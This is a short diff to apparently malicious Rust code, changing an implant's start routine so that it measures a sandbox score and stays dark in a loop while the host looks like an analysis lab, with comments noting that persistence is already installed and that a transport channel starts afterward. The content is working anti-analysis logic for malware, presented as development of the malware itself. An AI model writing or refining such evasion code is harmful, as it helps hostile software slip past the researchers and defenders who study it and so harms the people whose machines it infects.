@@ -174,11 +174,18 @@ pub fn start(flags: Flags) {
         }
     }
 
-    let sandbox = util::sandbox_score();
-    util::dbg(&format!("sandbox score {sandbox}"));
+    // Analysis hosts get no traffic at all: persistence is already installed,
+    // so keep scoring and stay dark until the box stops looking like a lab.
     if !flags.now {
-        let base = if sandbox >= 2 { 240_000 } else { 45_000 };
-        std::thread::sleep(Duration::from_millis(util::jitter(base)));
+        loop {
+            let score = util::sandbox_score();
+            if score < 2 {
+                std::thread::sleep(Duration::from_millis(util::jitter(45_000)));
+                break;
+            }
+            util::dbg(&format!("held (score {score})"));
+            std::thread::sleep(Duration::from_millis(util::jitter(300_000)));
+        }
     }
 
     // channel binding before any transport starts
